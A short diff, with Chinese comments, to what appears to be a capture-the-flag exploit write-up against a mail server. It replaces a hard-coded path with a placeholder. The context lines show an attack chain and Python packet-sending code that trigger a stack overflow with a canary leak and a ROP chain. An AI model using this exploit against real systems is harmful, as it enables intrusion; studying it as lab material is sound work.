@@ -15,7 +15,7 @@ attack_chain:
 - 攻击者发邮件给 update.event@hackemall.live 触发 update.event
 - build_packet: cmd + 3 位 length + data
 - SET /tmp/evil; NEW 0x10000 空数据; ATE 0x804 A
-- 写 /home/mailserver/data/<user> 主题 "NEW34|..." 注入 payload
+- 写 <WORKDIR>/data/<user> 主题 "NEW34|..." 注入 payload
 - NEW 0x34 + canary + PIE + ROP chain (长度字段）
 - 后续 ATF 追加 0x804 填充 + ROP
 - 邮件客户端读邮件触发栈溢出
@@ -85,7 +85,7 @@ def send_event(data, content=None):
 # 写大文件触发溢出
 send_event(build_packet(b"SET", b"/tmp/evil"))
 send_event(build_packet(b"NEW", str(size).zfill(4).encode() + data))  # size = 0x10000
-send_event(build_packet(b"SET", f"/home/mailserver/data/{username}".encode()))
+send_event(build_packet(b"SET", f"<WORKDIR>/data/{username}".encode()))
 send_event(build_packet(b"NEW", b"pwned", len("pwned") + 1))
 send_event(build_packet(b"ATE", b"/tmp/evil"))
 ```
